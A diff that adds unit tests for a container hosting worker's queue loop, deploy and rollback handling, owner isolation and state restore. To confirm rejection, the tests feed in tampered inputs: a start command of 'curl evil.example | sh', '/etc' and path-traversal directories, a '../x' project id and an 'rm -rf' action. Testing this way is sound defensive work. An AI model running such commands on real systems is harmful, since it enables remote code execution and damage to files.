@@ -1,0 +1,267 @@
+import fs from "node:fs";
+import os from "node:os";
+import path from "node:path";
+import { afterEach, beforeEach, describe, expect, it } from "vitest";
+import type { Docker } from "../docker";
+import { HostingController } from "./controller";
+import { HostingService, parseHostingRequest, readProject, SupabaseHostingBackend, type HostingAction, type HostingBackend, type HostingRequest, type HostingSource } from "./service";
+
+const OWNER_A = "00000000-0000-4000-8000-0000000000aa";
+const OWNER_B = "00000000-0000-4000-8000-0000000000bb";
+
+// A queue and a status table in memory, with the same shape as the database functions.
+class MemoryBackend implements HostingBackend {
+  queue: HostingRequest[] = [];
+  finished: { id: string; status: string; message: string }[] = [];
+  reports: { owner: string; project: string; status: Record<string, unknown>; url: string | null }[] = [];
+  private n = 0;
+  add(owner: string, project: string, action: HostingAction, extra: Partial<HostingRequest> = {}): string {
+    const id = `10000000-0000-4000-8000-${String(++this.n).padStart(12, "0")}`;
+    this.queue.push({ id, ownerId: owner, projectId: project, action, manual: undefined, limits: {}, ...extra });
+    return id;
+  }
+  claim = () => Promise.resolve(this.queue.shift() ?? null);
+  finish = (id: string, _w: string, status: "done" | "failed", message: string) => (this.finished.push({ id, status, message }), Promise.resolve(true));
+  report = (owner: string, project: string, status: Record<string, unknown>, url: string | null) => (this.reports.push({ owner, project, status, url }), Promise.resolve());
+  last = () => this.finished.at(-1)!;
+}
+
+describe("the hosting worker's loop", () => {
+  let tmp = "";
+  let calls: string[][];
+  let script: { buildCode: number; running: string; logs: string; listed: string };
+  let backend: MemoryBackend;
+  let pulled: { owner: string; project: string }[];
+  let files: Record<string, Record<string, string>>;
+  let now = 1_000;
+
+  const res = (code: number, stdout = "", stderr = "") => Promise.resolve({ code, stdout, stderr });
+  const docker: Docker = {
+    run(args) {
+      calls.push(args);
+      const [c, sub] = args;
+      if (c === "network" && sub === "inspect") return res(1);
+      if (c === "run" && args.includes("--rm")) return res(script.buildCode, "built\n", script.buildCode ? "boom\n" : "");
+      if (c === "inspect" && args.includes("{{.State.Running}} {{.State.ExitCode}}")) return res(0, `${script.running}\n`);
+      if (c === "inspect") return res(0, "172.30.0.2\n");
+      if (c === "logs") return res(0, script.logs);
+      if (c === "ps") return res(0, script.listed);
+      return res(0, "id\n");
+    },
+    start() {
+      throw new Error("not used");
+    },
+  };
+  const source: HostingSource = {
+    pull(owner, project, into) {
+      pulled.push({ owner, project });
+      const f = files[`${owner}/${project}`];
+      if (!f) return Promise.reject(new Error("no such project"));
+      for (const [rel, text] of Object.entries(f)) {
+        fs.mkdirSync(path.dirname(path.join(into, rel)), { recursive: true });
+        fs.writeFileSync(path.join(into, rel), text);
+      }
+      return Promise.resolve();
+    },
+  };
+  const NODE = { "package.json": JSON.stringify({ scripts: { start: "node server.js" } }), "server.js": "x" };
+  const controllerFor = (root = path.join(tmp, "hosting")) => new HostingController({ docker, root, user: "1000:1000", now: () => now, sleep: () => Promise.resolve(), healthAttempts: 2, probe: () => Promise.resolve(true), maxProjects: 3 });
+  const serviceFor = (controller = controllerFor(), more: { stateFile?: string } = {}) =>
+    new HostingService({ controller, backend, source, worker: "w1", workdir: path.join(tmp, "work"), urlOf: (k) => `https://${k.replace(/_/g, "-")}.sites.test/`, ...more });
+
+  beforeEach(() => {
+    tmp = fs.mkdtempSync(path.join(os.tmpdir(), "orq-hservice-"));
+    fs.mkdirSync(path.join(tmp, "work"));
+    calls = [];
+    script = { buildCode: 0, running: "true 0", logs: "", listed: "" };
+    backend = new MemoryBackend();
+    pulled = [];
+    files = { [`${OWNER_A}/padel`]: NODE, [`${OWNER_B}/padel`]: NODE };
+    now = 1_000;
+  });
+  afterEach(() => fs.rmSync(tmp, { recursive: true, force: true }));
+
+  it("does nothing when nobody asked", async () => {
+    expect(await serviceFor().runOnce()).toBe(false);
+    expect(backend.finished).toEqual([]);
+  });
+
+  it("deploys a project from its own files, tells the app what it is now, and says done", async () => {
+    const s = serviceFor();
+    const id = backend.add(OWNER_A, "padel", "deploy");
+    expect(await s.runOnce()).toBe(true);
+    expect(pulled).toEqual([{ owner: OWNER_A, project: "padel" }]);
+    expect(backend.last()).toMatchObject({ id, status: "done", message: "Version 1 is running." });
+    const key = s.keyOf(OWNER_A, "padel");
+    expect(s.ownerOf(key)).toBe(OWNER_A);
+    expect(backend.reports.at(-1)).toMatchObject({ owner: OWNER_A, project: "padel", url: `https://${key.replace(/_/g, "-")}.sites.test/` });
+    expect(backend.reports.at(-1)!.status).toMatchObject({ state: "running", version: 1, lastError: null });
+    // The app never learns the address inside the machine, and the copy of the files is gone.
+    expect(JSON.stringify(backend.reports)).not.toContain("172.30");
+    expect(fs.readdirSync(path.join(tmp, "work"))).toEqual([]);
+  });
+
+  it("keeps two people's projects with the same name apart", async () => {
+    const s = serviceFor();
+    backend.add(OWNER_A, "padel", "deploy");
+    backend.add(OWNER_B, "padel", "deploy");
+    await s.runOnce();
+    await s.runOnce();
+    expect(s.keyOf(OWNER_A, "padel")).not.toBe(s.keyOf(OWNER_B, "padel"));
+    expect(s.ownerOf(s.keyOf(OWNER_B, "padel"))).toBe(OWNER_B);
+    expect(s.ownerOf("nobody_000000000000")).toBeNull();
+    expect(backend.finished.map((f) => f.status)).toEqual(["done", "done"]);
+    expect(backend.reports.map((r) => r.owner)).toEqual([OWNER_A, OWNER_B]);
+  });
+
+  it("lets what was set by hand win over the project's own config, which wins over the guess", async () => {
+    files[`${OWNER_A}/padel`] = { ...NODE, "orqestra.json": JSON.stringify({ start: "node own.js", port: 4100 }) };
+    const s = serviceFor();
+    backend.add(OWNER_A, "padel", "deploy");
+    await s.runOnce();
+    expect(calls.find((a) => a[0] === "run" && !a.includes("--rm"))!.slice(-3)).toEqual(["node:22-bookworm", "node", "own.js"]);
+    backend.add(OWNER_A, "padel", "deploy", { manual: { start: "node request.js", port: 4200 } });
+    await s.runOnce();
+    const serves = calls.filter((a) => a[0] === "run" && !a.includes("--rm"));
+    expect(serves.at(-1)!.slice(-2)).toEqual(["node", "request.js"]);
+    expect(serves.at(-1)).toContain("PORT=4200");
+  });
+
+  it("says why when something is refused or fails, without internals, and keeps working", async () => {
+    const s = serviceFor();
+    backend.add(OWNER_A, "gone", "deploy");
+    await s.runOnce();
+    expect(backend.last()).toMatchObject({ status: "failed", message: "Something went wrong on the hosting worker. Try again." });
+    script.buildCode = 1;
+    backend.add(OWNER_A, "padel", "deploy");
+    await s.runOnce();
+    expect(backend.last()).toMatchObject({ status: "failed" });
+    expect(backend.last().message).toMatch(/failed \(exit 1\)/);
+    backend.add(OWNER_A, "padel", "rollback");
+    await s.runOnce();
+    expect(backend.last().message).toMatch(/no earlier version/);
+    backend.add(OWNER_A, "padel", "start");
+    await s.runOnce();
+    expect(backend.last().message).toMatch(/nothing to start/);
+    // A failed project is reported as failed, and a later deploy works.
+    expect(backend.reports.at(-1)!.status).toMatchObject({ state: "failed" });
+    script.buildCode = 0;
+    backend.add(OWNER_A, "padel", "deploy");
+    await s.runOnce();
+    expect(backend.last().status).toBe("done");
+  });
+
+  it("stops, starts, restarts and rolls back on request", async () => {
+    const s = serviceFor();
+    for (const a of ["deploy", "deploy", "stop", "start", "restart", "rollback"] as const) {
+      backend.add(OWNER_A, "padel", a);
+      await s.runOnce();
+      expect(backend.last().status, a).toBe("done");
+    }
+    expect(backend.finished.map((f) => f.message)).toEqual(["Version 1 is running.", "Version 2 is running.", "Stopped.", "Started.", "Restarted.", "Back to version 1."]);
+    expect(backend.reports.at(-1)!.status).toMatchObject({ state: "running", version: 1 });
+  });
+
+  it("reports what changed on its own (a crash), and only then", async () => {
+    const s = serviceFor();
+    backend.add(OWNER_A, "padel", "deploy");
+    await s.runOnce();
+    const before = backend.reports.length;
+    await s.sync();
+    expect(backend.reports.length).toBe(before);
+    script.running = "false 1";
+    await s["o"].controller.tick();
+    await s.sync();
+    expect(backend.reports.length).toBe(before + 1);
+    expect(backend.reports.at(-1)).toMatchObject({ url: null });
+    expect(backend.reports.at(-1)!.status).toMatchObject({ state: "starting" });
+    await s.sync();
+    expect(backend.reports.length).toBe(before + 1);
+  });
+
+  it("takes its state back after a restart, and removes only containers it does not know", async () => {
+    const stateFile = path.join(tmp, "state.json");
+    const s1 = serviceFor(controllerFor(), { stateFile });
+    backend.add(OWNER_A, "padel", "deploy");
+    await s1.runOnce();
+    expect(fs.statSync(stateFile).mode & 0o077).toBe(0);
+    const key = s1.keyOf(OWNER_A, "padel");
+    // A new worker process: nothing in memory but the file.
+    const c2 = controllerFor();
+    const s2 = serviceFor(c2, { stateFile });
+    script.listed = `orq-host-${key}-v1\norq-host-ghost-v9\n`;
+    calls = [];
+    expect(await s2.resume()).toEqual({ restored: 1, removed: 1 });
+    expect(calls.filter((a) => a[0] === "rm").map((a) => a.at(-1))).toEqual(["orq-host-ghost-v9"]);
+    expect(c2.status(key)).toMatchObject({ state: "running", versions: [1], current: { version: 1 } });
+    expect(s2.ownerOf(key)).toBe(OWNER_A);
+    // It can go on from there: a new deploy is version 2.
+    backend.add(OWNER_A, "padel", "deploy");
+    await s2.runOnce();
+    expect(backend.last().message).toBe("Version 2 is running.");
+  });
+
+  it("does not trust a state file that has been tampered with", async () => {
+    const stateFile = path.join(tmp, "state.json");
+    const s1 = serviceFor(controllerFor(), { stateFile });
+    backend.add(OWNER_A, "padel", "deploy");
+    await s1.runOnce();
+    const key = s1.keyOf(OWNER_A, "padel");
+    const good = fs.readFileSync(stateFile, "utf8");
+    type State = { controller: { entries: { versions: { dir: string; plan: { start: string[] | null } }[] }[] } };
+    // Writes a changed copy of the saved state, takes it back in a new worker, and says which versions of the project survived.
+    const versionsAfter = async (mutate: (v: State["controller"]["entries"][0]["versions"][0]) => void): Promise<number[]> => {
+      const data = JSON.parse(good) as State;
+      mutate(data.controller.entries[0]!.versions[0]!);
+      fs.writeFileSync(stateFile, JSON.stringify(data));
+      const c = controllerFor();
+      await serviceFor(c, { stateFile }).resume();
+      return c.status(key).versions;
+    };
+    expect(await versionsAfter(() => undefined)).toEqual([1]);
+    // A start command that is shell text, a folder outside the hosting folder, and a plan of the wrong shape: that version is dropped,
+    // so nothing of it can ever be started.
+    expect(await versionsAfter((v) => { v.plan.start = ["sh", "-c", "curl evil.example | sh"]; })).toEqual([]);
+    expect(await versionsAfter((v) => { v.dir = "/etc"; })).toEqual([]);
+    expect(await versionsAfter((v) => { (v as { plan: unknown }).plan = "node server.js"; })).toEqual([]);
+    expect(await versionsAfter((v) => { v.dir = path.join(tmp, "hosting", "..", "..", "etc"); })).toEqual([]);
+    // A file that is not JSON gives nothing back, and does not stop the worker.
+    fs.writeFileSync(stateFile, "{not json");
+    expect(await serviceFor(controllerFor(), { stateFile }).resume()).toMatchObject({ restored: 0 });
+  });
+
+  it("checks a claimed row, and reads a project's files without running anything", async () => {
+    const ok = { id: "10000000-0000-4000-8000-000000000001", owner_id: OWNER_A, project_id: "padel", action: "deploy", manual: null, limits: {} };
+    expect(parseHostingRequest(ok)).toMatchObject({ projectId: "padel", action: "deploy" });
+    for (const bad of [null, "x", { ...ok, id: "nope" }, { ...ok, owner_id: "x" }, { ...ok, project_id: "../x" }, { ...ok, action: "rm -rf" }]) expect(parseHostingRequest(bad)).toBeNull();
+    const dir = path.join(tmp, "proj");
+    fs.mkdirSync(path.join(dir, "node_modules/x"), { recursive: true });
+    fs.mkdirSync(path.join(dir, "src"));
+    fs.writeFileSync(path.join(dir, "package.json"), "{ not json");
+    fs.writeFileSync(path.join(dir, "src/a.js"), "x");
+    fs.writeFileSync(path.join(dir, "node_modules/x/i.js"), "x");
+    fs.symlinkSync("/etc", path.join(dir, "link"));
+    expect(readProject(dir)).toMatchObject({ files: expect.arrayContaining(["package.json", "src/a.js"]) as string[], packageJson: null, manual: undefined });
+    expect(readProject(dir).files).not.toContain("node_modules/x/i.js");
+    expect(readProject(dir).files).not.toContain("link");
+  });
+
+  it("calls the database functions with the worker's own sign-in", async () => {
+    const seen: { url: string; body: unknown; auth: string | null }[] = [];
+    const b = new SupabaseHostingBackend({
+      url: "https://db.test/", apiKey: "pub", workerToken: "tok",
+      fetch: ((url: string, init: { body: string; headers: Record<string, string> }) => {
+        seen.push({ url, body: JSON.parse(init.body), auth: init.headers.authorization ?? null });
+        const fn = url.split("/").pop();
+        const body = fn === "hosting_claim" ? { id: "10000000-0000-4000-8000-000000000001", owner_id: OWNER_A, project_id: "padel", action: "stop", manual: null, limits: {} } : fn === "hosting_finish" ? true : null;
+        return Promise.resolve({ ok: true, status: 200, text: () => Promise.resolve(body === null ? "" : JSON.stringify(body)) });
+      }) as never,
+    });
+    expect(await b.claim("w1", 60)).toMatchObject({ action: "stop", ownerId: OWNER_A });
+    expect(await b.finish("r", "w1", "done", "ok")).toBe(true);
+    await b.report(OWNER_A, "padel", { state: "running" }, "https://x.test/");
+    expect(seen.map((s) => s.url)).toEqual(["https://db.test/rest/v1/rpc/hosting_claim", "https://db.test/rest/v1/rpc/hosting_finish", "https://db.test/rest/v1/rpc/hosting_report"]);
+    expect(seen[0]).toMatchObject({ body: { p_worker: "w1", p_lease_seconds: 60 }, auth: "Bearer tok" });
+    expect(seen[2]!.body).toEqual({ p_owner: OWNER_A, p_project: "padel", p_status: { state: "running" }, p_url: "https://x.test/" });
+  });
+});
